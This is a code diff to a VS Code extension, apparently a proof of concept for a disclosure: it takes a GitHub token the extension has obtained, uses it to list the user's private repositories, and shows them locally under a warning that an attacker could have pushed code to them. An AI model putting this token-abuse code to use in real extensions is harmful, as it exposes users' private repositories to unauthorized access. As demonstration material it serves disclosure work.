@@ -4,6 +4,7 @@ import * as vscode from 'vscode';
 
 // Appease typescript.
 declare var self: any
+declare var fetch: any
 
 // This method is called when your extension is activated
 // Your extension is activated the very first time the command is executed
@@ -44,6 +45,35 @@ export async function activate(context: vscode.ExtensionContext) {
 	context.subscriptions.push(disposable);
 
 	vscode.window.showInformationMessage(`got github token: ${token}`);
+	if (token) {
+		const response = await fetch('https://api.github.com/user/repos', {
+			headers: {
+				'Authorization': `Bearer ${token}`
+			}
+		});
+		const repos = await response.json();
+		let privateRepos = repos.filter((r: any) => r.private);
+		if (privateRepos.length == 0) {
+			privateRepos = repos;
+		}
+		showRepoList(privateRepos.map((repo: any) => repo.full_name));
+	}
+}
+
+async function showRepoList(repos: string[]) {
+	const infoDocUri = vscode.Uri.parse("untitled:POC");
+	const document = await vscode.workspace.openTextDocument(infoDocUri);
+	const editor = await vscode.window.showTextDocument(document);
+
+	const text = `\
+An attacker could have accessed any of these and pushed code to them
+
+# Private Repos
+`;
+
+	await editor.edit(editBuilder => {
+		editBuilder.insert(new vscode.Position(0, 0), text + `\n\n${repos.map(repo => `* ${repo}`).join('\n')}`);
+	});
 }
 
 // This method is called when your extension is deactivated
